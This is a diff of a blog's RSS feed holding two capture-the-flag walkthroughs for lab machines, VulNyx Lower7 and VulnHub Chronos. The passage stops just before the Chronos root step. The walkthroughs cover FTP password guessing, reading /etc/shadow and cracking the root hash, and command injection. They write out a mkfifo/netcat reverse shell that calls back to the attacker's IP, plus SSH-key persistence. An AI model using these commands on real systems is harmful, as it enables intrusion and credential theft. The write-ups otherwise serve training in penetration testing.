@@ -1,85 +1,264 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Nodejs on Null Blog</title>
     <link>https://nvru.github.io/tags/nodejs/</link>
     <description>Recent content in Nodejs on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Tue, 03 Nov 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/nodejs/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Tue, 03 Nov 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/nodejs/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Lower7 - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnyx/lower7/</link>
       <pubDate>Tue, 03 Nov 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnyx/lower7/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform&lt;/strong&gt;: &lt;code&gt;VulNyx&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty&lt;/strong&gt;: &lt;code&gt;Low&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS&lt;/strong&gt;: &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.11&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, obtain initial access through FTP and a Node.js file upload, and escalate privileges to root using the shadow group.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;p&gt;I started with RustScan to identify the exposed ports and running services.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.11 -b &lt;span style=&#34;color:#ae81ff&#34;&gt;500&lt;/span&gt; -- -sC -sV -A -oN nmap/init
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp   open  ftp     syn-ack vsftpd 2.0.8 or later
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3000/tcp open  http    syn-ack Node.js (Express middleware)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Site doesn&amp;#39;t have a title (text/html; charset=utf-8).
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-methods:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  Supported Methods: GET HEAD POST OPTIONS
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the VulNyx Lower7 machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform</strong>: <code>VulNyx</code></li>
+<li><strong>Difficulty</strong>: <code>Low</code></li>
+<li><strong>OS</strong>: <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.11</code></li>
+</ul>
+<p>The objective was to enumerate the target, obtain initial access through FTP and a Node.js file upload, and escalate privileges to root using the shadow group.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<p>I started with RustScan to identify the exposed ports and running services.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.11 -b <span style="color:#ae81ff">500</span> -- -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>21/tcp   open  ftp     syn-ack vsftpd 2.0.8 or later
+</span></span><span style="display:flex;"><span>3000/tcp open  http    syn-ack Node.js (Express middleware)
+</span></span><span style="display:flex;"><span>|_http-title: Site doesn&#39;t have a title (text/html; charset=utf-8).
+</span></span><span style="display:flex;"><span>| http-methods:
+</span></span><span style="display:flex;"><span>|_  Supported Methods: GET HEAD POST OPTIONS
+</span></span></code></pre></div><p>Only two services were exposed:</p>
+<ul>
+<li><strong>21/tcp:</strong> FTP (vsftpd).</li>
+<li><strong>3000/tcp:</strong> HTTP (Node.js / Express).</li>
+</ul>
+<p>FTP looked interesting, so I decided to investigate it first.</p>
+<hr>
+<h2 id="ftp-enumeration">FTP Enumeration</h2>
+<h3 id="anonymous-ftp-access">Anonymous FTP Access</h3>
+<p>I tried connecting to the FTP service using anonymous authentication.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ftp anonymous@10.10.10.11
+</span></span></code></pre></div><p>The server returned an interesting message containing a username:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>a.clark
+</span></span></code></pre></div><p><img alt="FTP anonymous message" loading="lazy" src="/images/vulnyx/lower7/ftp_message.png"></p>
+<h3 id="discovering-ftp-credentials">Discovering FTP Credentials</h3>
+<p>Since I had discovered a valid username, I investigated whether I could recover its password using a password wordlist.</p>
+<p>The attempt was successful, and I obtained valid FTP credentials for <code>a.clark</code>.</p>
+<p><img alt="Hydra FTP credentials" loading="lazy" src="/images/vulnyx/lower7/hydra_clark.png"></p>
+<p>I successfully authenticated to FTP as <code>a.clark</code>.</p>
+<p><img alt="FTP login as a.clark" loading="lazy" src="/images/vulnyx/lower7/ftp_clark.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="enumerating-the-web-application">Enumerating the Web Application</h3>
+<p>Next, I checked the website running on port 3000.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://10.10.10.11:3000
+</span></span></code></pre></div><p>The website displayed a default page without any particularly useful information.</p>
+<p><img alt="HTTP website" loading="lazy" src="/images/vulnyx/lower7/http.png"></p>
+<h3 id="investigating-file-uploads">Investigating File Uploads</h3>
+<p>Since I already had FTP access as <code>a.clark</code>, I started investigating whether I could upload files that would be accessible through the web application.</p>
+<p>I first tried uploading a simple HTML file.</p>
+<p>However, the web application did not serve the uploaded HTML file as expected.</p>
+<p><img alt="HTML upload attempt" loading="lazy" src="/images/vulnyx/lower7/upload_html.png"></p>
+<p>I then experimented with JavaScript files.</p>
+<p>Interestingly, JavaScript files were accepted and processed by the application, while HTML and PHP files were not.</p>
+<p><img alt="HTML file not accepted" loading="lazy" src="/images/vulnyx/lower7/html_no.png"></p>
+<p>This gave me a new direction.</p>
+<p><img alt="JavaScript work" loading="lazy" src="/images/vulnyx/lower7/js.png"></p>
+<p>By abusing the JavaScript upload functionality, I managed to obtain a reverse shell as <code>a.clark</code>.</p>
+<p><img alt="Reverse shell as a.clark" loading="lazy" src="/images/vulnyx/lower7/rev_shell.png"></p>
+<p>I now had initial access to the machine.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="checking-sudo-and-doas-permissions">Checking Sudo and Doas Permissions</h3>
+<p>After obtaining access as <code>a.clark</code>, I started the usual privilege-escalation enumeration.</p>
+<p>First, I checked for sudo and doas permissions.</p>
+<p><img alt="Checking sudo and doas" loading="lazy" src="/images/vulnyx/lower7/sudo_doas_no.png"></p>
+<p>There were no useful permissions.</p>
+<h3 id="checking-other-users">Checking Other Users</h3>
+<p>Next, I checked the local user accounts.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/passwd | grep sh$
+</span></span></code></pre></div><p><img alt="Checking local users" loading="lazy" src="/images/vulnyx/lower7/no_users.png"></p>
+<p>There were no other interesting user accounts besides <code>a.clark</code>.</p>
+<h3 id="discovering-the-shadow-group">Discovering the Shadow Group</h3>
+<p>While checking the current user&rsquo;s group memberships, I noticed something interesting.</p>
+<p><code>a.clark</code> was a member of the <code>shadow</code> group.</p>
+<p><img alt="Shadow group membership" loading="lazy" src="/images/vulnyx/lower7/shadow_group.png"></p>
+<p>This was particularly interesting because members of this group can potentially read <code>/etc/shadow</code>, depending on the file permissions.</p>
+<p>I checked the file and discovered that the password hashes were accessible.</p>
+<p><img alt="Reading /etc/shadow" loading="lazy" src="/images/vulnyx/lower7/etc_shadow.png"></p>
+<h3 id="cracking-the-root-password">Cracking the Root Password</h3>
+<p>Since I could access <code>/etc/shadow</code>, I extracted the root password hash and prepared it for offline password auditing.</p>
+<p>I used John the Ripper with the RockYou wordlist.</p>
+<p>The attempt successfully recovered the root password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>bassman
+</span></span></code></pre></div><p><img alt="Cracking the root password" loading="lazy" src="/images/vulnyx/lower7/root_crack.png"></p>
+<h3 id="obtaining-root-access">Obtaining Root Access</h3>
+<p>With the recovered password, I switched to the root account.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su root
+</span></span></code></pre></div><p>The authentication was successful!</p>
+<p>I now had root access to the machine.</p>
+<p><img alt="Root access" loading="lazy" src="/images/vulnyx/lower7/root.png"></p>
+<hr>
+<h2 id="attack-path-summary">Attack Path Summary</h2>
+<ol>
+<li>Enumerate the target and discover FTP and HTTP services.</li>
+<li>Connect anonymously to FTP and discover the username <code>a.clark</code>.</li>
+<li>Recover the FTP password.</li>
+<li>Authenticate to FTP as <code>a.clark</code>.</li>
+<li>Investigate the Node.js application and its file upload functionality.</li>
+<li>Discover that JavaScript files are accepted.</li>
+<li>Obtain a reverse shell as <code>a.clark</code>.</li>
+<li>Enumerate sudo permissions, groups, and local users.</li>
+<li>Discover that <code>a.clark</code> belongs to the <code>shadow</code> group.</li>
+<li>Read <code>/etc/shadow</code> and recover the root password offline.</li>
+<li>Switch to root using the recovered password.</li>
+</ol>
+<hr>
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ul>
+<li>Anonymous FTP access can disclose useful information, including usernames.</li>
+<li>Always investigate file upload functionality when interacting with web applications.</li>
+<li>Different file extensions may be handled differently by the application.</li>
+<li>Always check user group memberships during Linux privilege-escalation enumeration.</li>
+<li>Membership in the <code>shadow</code> group can expose sensitive password hashes.</li>
+<li>Weak passwords can make offline password recovery possible.</li>
+<li>Always check whether recovered credentials can be used with <code>su</code>.</li>
+</ul>
+<p>This machine was a good example of how information disclosed through FTP can lead to initial access, while an interesting group membership can provide a path to root.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>a.clark: dragon
+</span></span><span style="display:flex;"><span>root:bassman
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:9f903b45d270a2d0b95c68b4f3aac03f
+</span></span><span style="display:flex;"><span>root:97b79229372dea359415afef3e350241
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Chronos - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnhub/chronos/</link>
       <pubDate>Sun, 19 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnhub/chronos/</guid>
-      
-      <description>&lt;h2 id=&#34;chronos---walkthrough&#34;&gt;Chronos - Walkthrough&lt;/h2&gt;
-&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.151.249.142&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.151.249.111&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through a &lt;strong&gt;command injection vulnerability&lt;/strong&gt;, and escalate privileges by exploiting a vulnerable &lt;strong&gt;express-fileupload&lt;/strong&gt; application running on an internal service.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/vulnhub/chronos/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.151.249.111
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.151.249.111:22
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.151.249.111:80
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.151.249.111:8000
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;To gather additional information, I performed a full Nmap scan.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;sudo nmap -sSCV -A -p22,80,3306,8080 -oN nmap/ports 10.151.249.111
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;nmap-output&#34;&gt;Nmap Output&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Starting Nmap 7.99 ( https://nmap.org ) at 2026-05-26 00:07 +0200
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Nmap scan report for 10.151.249.111
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Host is up (0.00030s latency).
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE  SERVICE    VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open   ssh        OpenSSH 7.6p1 Ubuntu 4ubuntu0.3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp   open   http       Apache httpd 2.4.29 ((Ubuntu))
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3306/tcp closed mysql
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;8080/tcp closed http-proxy
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OS: Linux
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only SSH and Apache were publicly accessible, so web enumeration became the next step.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Chronos machine.</description>
+      <content:encoded><![CDATA[<h2 id="chronos---walkthrough">Chronos - Walkthrough</h2>
+<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.151.249.142</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.151.249.111</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through a <strong>command injection vulnerability</strong>, and escalate privileges by exploiting a vulnerable <strong>express-fileupload</strong> application running on an internal service.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/vulnhub/chronos/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.151.249.111
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Open 10.151.249.111:22
+</span></span><span style="display:flex;"><span>Open 10.151.249.111:80
+</span></span><span style="display:flex;"><span>Open 10.151.249.111:8000
+</span></span></code></pre></div><p>To gather additional information, I performed a full Nmap scan.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo nmap -sSCV -A -p22,80,3306,8080 -oN nmap/ports 10.151.249.111
+</span></span></code></pre></div><h3 id="nmap-output">Nmap Output</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Starting Nmap 7.99 ( https://nmap.org ) at 2026-05-26 00:07 +0200
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Nmap scan report for 10.151.249.111
+</span></span><span style="display:flex;"><span>Host is up (0.00030s latency).
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PORT     STATE  SERVICE    VERSION
+</span></span><span style="display:flex;"><span>22/tcp   open   ssh        OpenSSH 7.6p1 Ubuntu 4ubuntu0.3
+</span></span><span style="display:flex;"><span>80/tcp   open   http       Apache httpd 2.4.29 ((Ubuntu))
+</span></span><span style="display:flex;"><span>3306/tcp closed mysql
+</span></span><span style="display:flex;"><span>8080/tcp closed http-proxy
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux
+</span></span></code></pre></div><p>Only SSH and Apache were publicly accessible, so web enumeration became the next step.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h2 id="apache-web-server">Apache Web Server</h2>
+<p>Browsing to the web server initially displayed a simple page showing only the text <strong>&ldquo;Chronos&rdquo;</strong> in a custom font.</p>
+<p><img alt="Http" loading="lazy" src="/images/vulnhub/chronos/http.png"></p>
+<p>Viewing the page source revealed an interesting virtual host:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>chrono.local
+</span></span></code></pre></div><p>After adding the hostname to my <code>/etc/hosts</code> file, the website changed and loaded the actual application. This page displayed the current date and time.</p>
+<p>Inspecting the browser&rsquo;s <strong>Developer Tools</strong> showed that the application retrieved the time using the following endpoint:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/date?format=base58
+</span></span></code></pre></div><p>The <code>format</code> parameter immediately stood out because its value appeared to be passed directly to the backend without proper validation, making it a good candidate for command injection testing.</p>
+<hr>
+<h2 id="command-injection">Command Injection</h2>
+<p>To verify my suspicion, I began testing the <code>format</code> parameter with simple command injection payloads. The application executed the supplied commands, confirming the vulnerability.</p>
+<p>After confirming code execution, I attempted to obtain a reverse shell. A standard Netcat payload failed, likely because the target&rsquo;s version of <code>nc</code> did not support the required options.</p>
+<p>I then switched to the classic <code>mkfifo</code> reverse shell payload.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2&gt;&amp;<span style="color:#ae81ff">1</span> | nc 10.151.249.142 <span style="color:#ae81ff">9001</span> &gt;/tmp/f
+</span></span></code></pre></div><p>This payload successfully connected back to my listener and provided a shell as the <code>www-data</code> user.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data--imera">www-data → imera</h3>
+<p>Checking sudo permissions showed that <code>www-data</code> had no useful privileges.</p>
+<p>While enumerating the system, I noticed a service listening only on localhost.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>127.0.0.1:8080
+</span></span></code></pre></div><p>I forwarded the port to my attacking machine using <code>socat</code>.</p>
+<p><img alt="Port Forwarding" loading="lazy" src="/images/vulnhub/chronos/socat.png"></p>
+<p>After opening the forwarded port in the browser, the page simply displayed:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Coming Soon...
+</span></span></code></pre></div><p><img alt="Coming Soon" loading="lazy" src="/images/vulnhub/chronos/co_soon.png"></p>
+<p>Searching the filesystem for this string quickly located the application&rsquo;s source code.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>grep -R <span style="color:#e6db74">&#34;Coming Soon&#34;</span> /opt
+</span></span></code></pre></div><p><img alt="Searching /opt" loading="lazy" src="/images/vulnhub/chronos/opt.png"></p>
+<p>The search pointed to an <code>index.js</code> file.</p>
+<p>Inspecting it revealed the application was using the vulnerable <strong>express-fileupload</strong> package.</p>
+<p><img alt="Application Source" loading="lazy" src="/images/vulnhub/chronos/serv_js.png"></p>
+<p>Searching for public exploits led to a known exploit for this vulnerable version.</p>
+<p><img alt="Exploit Reference" loading="lazy" src="/images/vulnhub/chronos/exp_git.png"></p>
+<p>Executing the exploit successfully provided a shell as <strong>imera</strong>.</p>
+<p><img alt="Shell as imera" loading="lazy" src="/images/vulnhub/chronos/rev_imera.png"></p>
+<hr>
+<h3 id="stabilizing-the-shell">Stabilizing the Shell</h3>
+<p>To obtain a fully interactive shell, I upgraded the TTY.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>python3 -c <span style="color:#e6db74">&#34;import pty; pty.spawn(&#39;/bin/bash&#39;)&#34;</span>
+</span></span></code></pre></div><p>After backgrounding the shell:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>stty raw -echo; fg
+</span></span><span style="display:flex;"><span>export TERM<span style="color:#f92672">=</span>xterm
+</span></span></code></pre></div><p>To maintain persistent access, I added my public SSH key.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>mkdir ~/.ssh
+</span></span><span style="display:flex;"><span>vi ~/.ssh/authorized_keys
+</span></span></code></pre></div><p>I was then able to connect directly through SSH.</p>
+<p><img alt="SSH as imera" loading="lazy" src="/images/vulnhub/chronos/ssh_imera.png"></p>
+<hr>
+<h3 id="imera--root">imera → root</h3>
+<p>After obtaining access as <code>imera</code>, I checked the user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The output showed that <code>imera</code> could execute both <code>node</code> and <code>npm</code> as <strong>root</strong> without requiring a password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>(ALL) NOPASSWD: /usr/local/bin/npm *
+</span></span><span style="display:flex;"><span>(ALL) NOPASSWD: /usr/local/bin/node *
+</span></span></code></pre></div><p>Since <code>node</code> can execute arbitrary JavaScript code, this effectively allows arbitrary command execution as the root user.</p>
+<p>A root shell can be spawned directly using Node&rsquo;s <code>child_process</code> module:</p>
